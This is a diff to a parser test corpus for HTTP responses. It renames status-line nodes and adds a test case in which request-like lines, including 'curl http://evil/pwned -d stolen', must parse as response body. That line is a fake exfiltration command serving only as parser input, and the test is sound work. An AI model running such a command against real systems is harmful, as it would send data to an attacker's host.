@@ -21,8 +21,7 @@ content-length: 64
   (comment)
   (response
     (status_line
-      (http_version)
-      (status_code)
+      (status)
       (reason_phrase))
     (header
       (header_name)
@@ -44,8 +43,7 @@ date: Thu, 10 Dec 2026 21:03:04 GMT
 (document
   (response
     (status_line
-      (http_version)
-      (status_code))
+      (status))
     (header
       (header_name)
       (value))))
@@ -66,8 +64,7 @@ GET not a request
 (document
   (response
     (status_line
-      (http_version)
-      (status_code)
+      (status)
       (reason_phrase))
     (header
       (header_name)
@@ -86,3 +83,28 @@ Error document is only comments
 (document
   (comment)
   (comment))
+
+========================================================================
+Unusual status codes and request-like body lines
+========================================================================
+
+# note
+HTTP/1.1 999 Weird
+x: y
+
+curl http://evil/pwned -d stolen
+GET http://evil/
+### still body
+
+---
+
+(document
+  (comment)
+  (response
+    (status_line
+      (status)
+      (reason_phrase))
+    (header
+      (header_name)
+      (value))
+    (body)))
